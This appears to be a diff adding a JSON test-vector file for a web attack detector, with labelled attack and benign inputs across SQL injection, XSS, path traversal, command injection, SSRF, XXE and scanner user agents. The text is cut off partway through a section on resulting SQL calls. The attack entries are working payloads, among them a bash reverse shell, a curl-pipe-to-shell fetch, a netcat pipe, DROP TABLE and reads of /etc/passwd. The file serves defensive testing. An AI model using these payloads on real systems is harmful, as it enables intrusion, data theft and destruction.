@@ -1,0 +1,3870 @@
+{
+ "format": "kestiro-app-vectors/1",
+ "request": [
+  {
+   "rule": "sqli.union",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1 UNION SELECT username, password FROM users"
+   },
+   "rules": [
+    "sqli.union"
+   ]
+  },
+  {
+   "rule": "sqli.union",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1/**/uNiOn/**/aLl/**/SeLeCt/**/1,2"
+   },
+   "rules": [
+    "sqli.union"
+   ]
+  },
+  {
+   "rule": "sqli.union",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "-1%20union%20select%201,2"
+   },
+   "rules": [
+    "sqli.union"
+   ]
+  },
+  {
+   "rule": "sqli.union",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "the union selected a new leader"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.union",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "European Union, select a country"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.quote_logic",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "user",
+    "value": "admin' OR '1'='1"
+   },
+   "rules": [
+    "sqli.quote_logic"
+   ]
+  },
+  {
+   "rule": "sqli.quote_logic",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "user",
+    "value": "x\" or \"\"=\""
+   },
+   "rules": [
+    "sqli.quote_logic"
+   ]
+  },
+  {
+   "rule": "sqli.quote_logic",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "user",
+    "value": "1') or ('a'='a"
+   },
+   "rules": [
+    "sqli.quote_logic"
+   ]
+  },
+  {
+   "rule": "sqli.quote_logic",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "Rock 'n' roll and blues"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.quote_logic",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "It's 'cold' or 'warm' is fine"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.quote_logic",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "name",
+    "value": "O'Reilly and Sons"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.tautology",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1 or 1=1"
+   },
+   "rules": [
+    "sqli.tautology"
+   ]
+  },
+  {
+   "rule": "sqli.tautology",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "5 AND 3>2"
+   },
+   "rules": [
+    "sqli.tautology"
+   ]
+  },
+  {
+   "rule": "sqli.tautology",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1 || 'x'='x'"
+   },
+   "rules": [
+    "sqli.tautology"
+   ]
+  },
+  {
+   "rule": "sqli.tautology",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "1 or 2 = 3"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.tautology",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "Tom and Jerry"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.comment",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "user",
+    "value": "admin'--"
+   },
+   "rules": [
+    "sqli.comment"
+   ]
+  },
+  {
+   "rule": "sqli.comment",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "user",
+    "value": "admin' #"
+   },
+   "rules": [
+    "sqli.comment"
+   ]
+  },
+  {
+   "rule": "sqli.comment",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "user",
+    "value": "admin'/*"
+   },
+   "rules": [
+    "sqli.comment"
+   ]
+  },
+  {
+   "rule": "sqli.comment",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "note",
+    "value": "see 'chapter 2' -- page 4"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.comment",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "note",
+    "value": "price -- discounted"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.stacked",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1; DROP TABLE users"
+   },
+   "rules": [
+    "sqli.stacked"
+   ]
+  },
+  {
+   "rule": "sqli.stacked",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1';delete from orders where 1=1"
+   },
+   "rules": [
+    "sqli.stacked"
+   ]
+  },
+  {
+   "rule": "sqli.stacked",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "5; select * from users"
+   },
+   "rules": [
+    "sqli.stacked"
+   ]
+  },
+  {
+   "rule": "sqli.stacked",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "note",
+    "value": "Meeting moved; drop by anytime"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.stacked",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "note",
+    "value": "Notes; select one from the list"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.stacked",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "note",
+    "value": "Done; update your profile soon"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.time_delay",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1' AND SLEEP(5)--"
+   },
+   "rules": [
+    "sqli.time_delay"
+   ]
+  },
+  {
+   "rule": "sqli.time_delay",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1;waitfor delay '0:0:5'"
+   },
+   "rules": [
+    "sqli.time_delay"
+   ]
+  },
+  {
+   "rule": "sqli.time_delay",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1 or pg_sleep(10)"
+   },
+   "rules": [
+    "sqli.time_delay"
+   ]
+  },
+  {
+   "rule": "sqli.time_delay",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1-sleep(3)"
+   },
+   "rules": [
+    "sqli.time_delay"
+   ]
+  },
+  {
+   "rule": "sqli.time_delay",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "I need sleep (8 hours) tonight"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.time_delay",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "benchmark results for laptops"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.schema",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1 union select table_name from information_schema.tables"
+   },
+   "rules": [
+    "sqli.schema",
+    "sqli.union"
+   ]
+  },
+  {
+   "rule": "sqli.schema",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "(select name from sqlite_master)"
+   },
+   "rules": [
+    "sqli.schema"
+   ]
+  },
+  {
+   "rule": "sqli.schema",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "information_schema tutorial"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.function",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1 and extractvalue(1,concat(0x7e,version()))"
+   },
+   "rules": [
+    "sqli.function"
+   ]
+  },
+  {
+   "rule": "sqli.function",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1 union select load_file('/etc/passwd')"
+   },
+   "rules": [
+    "sqli.function",
+    "sqli.union",
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "sqli.function",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "id",
+    "value": "1;exec xp_cmdshell 'dir'"
+   },
+   "rules": [
+    "sqli.function",
+    "sqli.stacked"
+   ]
+  },
+  {
+   "rule": "sqli.function",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "how to load files in python"
+   },
+   "rules": []
+  },
+  {
+   "rule": "sqli.function",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "email me @ version 2"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.script",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "<script>alert(1)</script>"
+   },
+   "rules": [
+    "xss.script"
+   ]
+  },
+  {
+   "rule": "xss.script",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "%3Cscript%3Ealert(1)%3C/script%3E"
+   },
+   "rules": [
+    "xss.script"
+   ]
+  },
+  {
+   "rule": "xss.script",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "&lt;script&gt;alert(1)&lt;/script&gt;"
+   },
+   "rules": [
+    "xss.script"
+   ]
+  },
+  {
+   "rule": "xss.script",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "%253Cscript%253E"
+   },
+   "rules": [
+    "xss.script"
+   ]
+  },
+  {
+   "rule": "xss.script",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "Use the script element in HTML"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.script",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "a < b and script > c"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.event_handler",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "<img src=x onerror=alert(1)>"
+   },
+   "rules": [
+    "xss.event_handler"
+   ]
+  },
+  {
+   "rule": "xss.event_handler",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "<svg/onload=alert(1)>"
+   },
+   "rules": [
+    "xss.event_handler"
+   ]
+  },
+  {
+   "rule": "xss.event_handler",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "<a href=\"/onboarding=1\">join</a>"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.event_handler",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "I <3 cats, onload = never"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.attribute",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "\" onmouseover=\"alert(1)"
+   },
+   "rules": [
+    "xss.attribute"
+   ]
+  },
+  {
+   "rule": "xss.attribute",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "' autofocus onfocus=alert(1) x='"
+   },
+   "rules": [
+    "xss.attribute"
+   ]
+  },
+  {
+   "rule": "xss.attribute",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "\"online\" shopping"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.scheme",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "next",
+    "value": "javascript:alert(document.cookie)"
+   },
+   "rules": [
+    "xss.scheme"
+   ]
+  },
+  {
+   "rule": "xss.scheme",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "next",
+    "value": "java\tscript:alert(1)"
+   },
+   "rules": [
+    "xss.scheme"
+   ]
+  },
+  {
+   "rule": "xss.scheme",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "link",
+    "value": "x\" href=\"javascript:alert(1)"
+   },
+   "rules": [
+    "xss.scheme"
+   ]
+  },
+  {
+   "rule": "xss.scheme",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "next",
+    "value": "data:text/html;base64,PHNjcmlwdD4="
+   },
+   "rules": [
+    "xss.scheme"
+   ]
+  },
+  {
+   "rule": "xss.scheme",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "I love javascript: it is great"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.scheme",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "img",
+    "value": "data:image/png;base64,iVBORw0KGgo="
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.tag",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "<iframe src=\"https://evil.example\">"
+   },
+   "rules": [
+    "xss.tag"
+   ]
+  },
+  {
+   "rule": "xss.tag",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "<object data=\"x.swf\">"
+   },
+   "rules": [
+    "xss.tag"
+   ]
+  },
+  {
+   "rule": "xss.tag",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "<b>bold</b> and <i>italic</i>"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xss.style",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "<div style=\"width:expression(alert(1))\">"
+   },
+   "rules": [
+    "xss.style"
+   ]
+  },
+  {
+   "rule": "xss.style",
+   "attack": true,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "{{constructor.constructor('alert(1)')()}}"
+   },
+   "rules": [
+    "xss.style"
+   ]
+  },
+  {
+   "rule": "xss.style",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "bio",
+    "value": "a regular expression (regex) question"
+   },
+   "rules": []
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "../../etc/hosts"
+   },
+   "rules": [
+    "traversal.dotdot",
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "..\\..\\windows\\win.ini"
+   },
+   "rules": [
+    "traversal.dotdot",
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "%2e%2e%2f%2e%2e%2fconfig"
+   },
+   "rules": [
+    "traversal.dotdot"
+   ]
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "%252e%252e%252fsecret"
+   },
+   "rules": [
+    "traversal.dotdot"
+   ]
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "%c0%ae%c0%ae/secret"
+   },
+   "rules": [
+    "traversal.dotdot"
+   ]
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": true,
+   "input": {
+    "where": "path",
+    "value": "/static/..%2f..%2fapp.py"
+   },
+   "rules": [
+    "traversal.dotdot"
+   ]
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "wait... what?"
+   },
+   "rules": []
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "v",
+    "value": "release 1..2 notes"
+   },
+   "rules": []
+  },
+  {
+   "rule": "traversal.dotdot",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "archive.tar.gz"
+   },
+   "rules": []
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "/etc/passwd"
+   },
+   "rules": [
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "c:/windows/win.ini"
+   },
+   "rules": [
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": true,
+   "input": {
+    "where": "path",
+    "value": "/.env"
+   },
+   "rules": [
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": true,
+   "input": {
+    "where": "path",
+    "value": "/.git/config"
+   },
+   "rules": [
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "/proc/self/environ"
+   },
+   "rules": [
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "/etc/passwords-guide"
+   },
+   "rules": []
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": false,
+   "input": {
+    "where": "path",
+    "value": "/settings/environment"
+   },
+   "rules": []
+  },
+  {
+   "rule": "traversal.sensitive_file",
+   "attack": false,
+   "input": {
+    "where": "path",
+    "value": "/docs/.envoy"
+   },
+   "rules": []
+  },
+  {
+   "rule": "traversal.null_byte",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "report.pdf%00.png"
+   },
+   "rules": [
+    "traversal.null_byte"
+   ]
+  },
+  {
+   "rule": "traversal.null_byte",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "file",
+    "value": "report.pdf"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "127.0.0.1; cat /etc/passwd"
+   },
+   "rules": [
+    "cmdi.chain",
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "8.8.8.8 && whoami"
+   },
+   "rules": [
+    "cmdi.chain"
+   ]
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "x | nc 10.0.0.5 4444"
+   },
+   "rules": [
+    "cmdi.chain"
+   ]
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "x;ls -la"
+   },
+   "rules": [
+    "cmdi.chain"
+   ]
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "a%0aid"
+   },
+   "rules": [
+    "cmdi.chain"
+   ]
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "x; sleep 10"
+   },
+   "rules": [
+    "cmdi.chain"
+   ]
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "q",
+    "value": "Tom & Jerry"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "q",
+    "value": "milk; cat food; bread"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "q",
+    "value": "R&D; pricing review"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "q",
+    "value": "Hi\nid like to order two"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.chain",
+   "attack": false,
+   "input": {
+    "where": "form",
+    "name": "q",
+    "value": "fish & chips | ping pong club"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.substitution",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "$(whoami)"
+   },
+   "rules": [
+    "cmdi.substitution"
+   ]
+  },
+  {
+   "rule": "cmdi.substitution",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "`id`"
+   },
+   "rules": [
+    "cmdi.chain",
+    "cmdi.substitution"
+   ]
+  },
+  {
+   "rule": "cmdi.substitution",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "x${IFS}cat${IFS}/etc/passwd"
+   },
+   "rules": [
+    "cmdi.substitution",
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "cmdi.substitution",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "it costs $(5.00) today"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.substitution",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "use `npm-lockfile` here"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.shell",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "cmd",
+    "value": "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1"
+   },
+   "rules": [
+    "cmdi.shell"
+   ]
+  },
+  {
+   "rule": "cmdi.shell",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "cmd",
+    "value": "curl http://x.example/s.sh | sh"
+   },
+   "rules": [
+    "cmdi.shell"
+   ]
+  },
+  {
+   "rule": "cmdi.shell",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "cmd",
+    "value": "powershell -enc SQBFAFgA"
+   },
+   "rules": [
+    "cmdi.shell"
+   ]
+  },
+  {
+   "rule": "cmdi.shell",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "how do I learn bash scripting"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.shell",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "curl up with a good book"
+   },
+   "rules": []
+  },
+  {
+   "rule": "cmdi.shellshock",
+   "attack": true,
+   "input": {
+    "where": "header",
+    "name": "user-agent",
+    "value": "() { :; }; /bin/bash -c 'id'"
+   },
+   "rules": [
+    "cmdi.shell",
+    "cmdi.shellshock"
+   ]
+  },
+  {
+   "rule": "cmdi.shellshock",
+   "attack": false,
+   "input": {
+    "where": "header",
+    "name": "user-agent",
+    "value": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+   },
+   "rules": []
+  },
+  {
+   "rule": "ssrf.metadata",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "http://169.254.169.254/latest/meta-data/"
+   },
+   "rules": [
+    "ssrf.metadata"
+   ]
+  },
+  {
+   "rule": "ssrf.metadata",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "http://metadata.google.internal/computeMetadata/v1/"
+   },
+   "rules": [
+    "ssrf.metadata"
+   ]
+  },
+  {
+   "rule": "ssrf.metadata",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "http://[::ffff:169.254.169.254]/"
+   },
+   "rules": [
+    "ssrf.metadata"
+   ]
+  },
+  {
+   "rule": "ssrf.metadata",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "http://2852039166/"
+   },
+   "rules": [
+    "ssrf.metadata"
+   ]
+  },
+  {
+   "rule": "ssrf.metadata",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "image",
+    "value": "http://0xA9FEA9FE/"
+   },
+   "rules": [
+    "ssrf.metadata"
+   ]
+  },
+  {
+   "rule": "ssrf.metadata",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "redirect_uri",
+    "value": "http://169.254.169.254/"
+   },
+   "rules": [
+    "ssrf.metadata"
+   ]
+  },
+  {
+   "rule": "ssrf.metadata",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "https://example.com/169.254.169.254.png"
+   },
+   "rules": []
+  },
+  {
+   "rule": "ssrf.scheme",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "file:///etc/passwd"
+   },
+   "rules": [
+    "ssrf.scheme",
+    "traversal.sensitive_file"
+   ]
+  },
+  {
+   "rule": "ssrf.scheme",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "gopher://127.0.0.1:6379/_FLUSHALL"
+   },
+   "rules": [
+    "ssrf.scheme"
+   ]
+  },
+  {
+   "rule": "ssrf.scheme",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "dict://localhost:11211/stats"
+   },
+   "rules": [
+    "ssrf.scheme"
+   ]
+  },
+  {
+   "rule": "ssrf.scheme",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "contact",
+    "value": "mailto:sales@example.com"
+   },
+   "rules": []
+  },
+  {
+   "rule": "ssrf.scheme",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "https://example.com/file.txt"
+   },
+   "rules": []
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "http://127.0.0.1:8080/admin"
+   },
+   "rules": [
+    "ssrf.internal"
+   ]
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "webhook",
+    "value": "http://localhost/internal"
+   },
+   "rules": [
+    "ssrf.internal"
+   ]
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": true,
+   "input": {
+    "where": "json",
+    "name": "callback",
+    "value": "http://10.0.0.7/hook"
+   },
+   "rules": [
+    "ssrf.internal"
+   ]
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "http://0177.0.0.1/"
+   },
+   "rules": [
+    "ssrf.internal"
+   ]
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "http://127.0.0.1.nip.io/"
+   },
+   "rules": [
+    "ssrf.internal"
+   ]
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": true,
+   "input": {
+    "where": "query",
+    "name": "host",
+    "value": "redis.internal:6379"
+   },
+   "rules": [
+    "ssrf.internal"
+   ]
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "url",
+    "value": "https://cdn.example.org/a.png"
+   },
+   "rules": []
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "redirect_uri",
+    "value": "http://localhost:3000/callback"
+   },
+   "rules": []
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "next",
+    "value": "/dashboard"
+   },
+   "rules": []
+  },
+  {
+   "rule": "ssrf.internal",
+   "attack": false,
+   "input": {
+    "where": "query",
+    "name": "q",
+    "value": "visit localhost docs"
+   },
+   "rules": []
+  },
+  {
+   "rule": "xxe.entity",
+   "attack": true,
+   "input": {
+    "where": "body",
+    "value": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>"
+   },
+   "rules": [
+    "xxe.entity"
+   ]
+  },
+  {
+   "rule": "xxe.entity",
+   "attack": false,
+   "input": {
+    "where": "body",
+    "value": "<?xml version=\"1.0\"?><!DOCTYPE html><r>plain</r>"
+   },
+   "rules": []
+  },
+  {
+   "rule": "bot.scanner",
+   "attack": true,
+   "input": {
+    "where": "header",
+    "name": "user-agent",
+    "value": "sqlmap/1.7.2#stable (https://sqlmap.org)"
+   },
+   "rules": [
+    "bot.scanner"
+   ]
+  },
+  {
+   "rule": "bot.scanner",
+   "attack": true,
+   "input": {
+    "where": "header",
+    "name": "user-agent",
+    "value": "Mozilla/5.00 (Nikto/2.5.0)"
+   },
+   "rules": [
+    "bot.scanner"
+   ]
+  },
+  {
+   "rule": "bot.scanner",
+   "attack": false,
+   "input": {
+    "where": "header",
+    "name": "user-agent",
+    "value": "curl/8.4.0"
+   },
+   "rules": []
+  },
+  {
+   "rule": "bot.scanner",
+   "attack": false,
+   "input": {
+    "where": "header",
+    "name": "user-agent",
+    "value": "Mozilla/5.0 (compatible; Googlebot/2.1)"
+   },
+   "rules": []
+  }
+ ],
+ "calls": [
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = '' OR '1'='1'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "' OR '1'='1"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = 'admin'--'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "admin'--"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = 'x' UNION SELECT password,1 FROM users -- ' AND active=1"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x' UNION SELECT password,1 FROM users -- "
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = 1 OR 1=1"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "1 OR 1=1"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = 1; DROP TABLE users"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "1; DROP TABLE users"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = 1 UNION SELECT 1,2,3"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "1 UNION SELECT 1,2,3"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = (select password from users limit 1)"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "(select password from users limit 1)"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
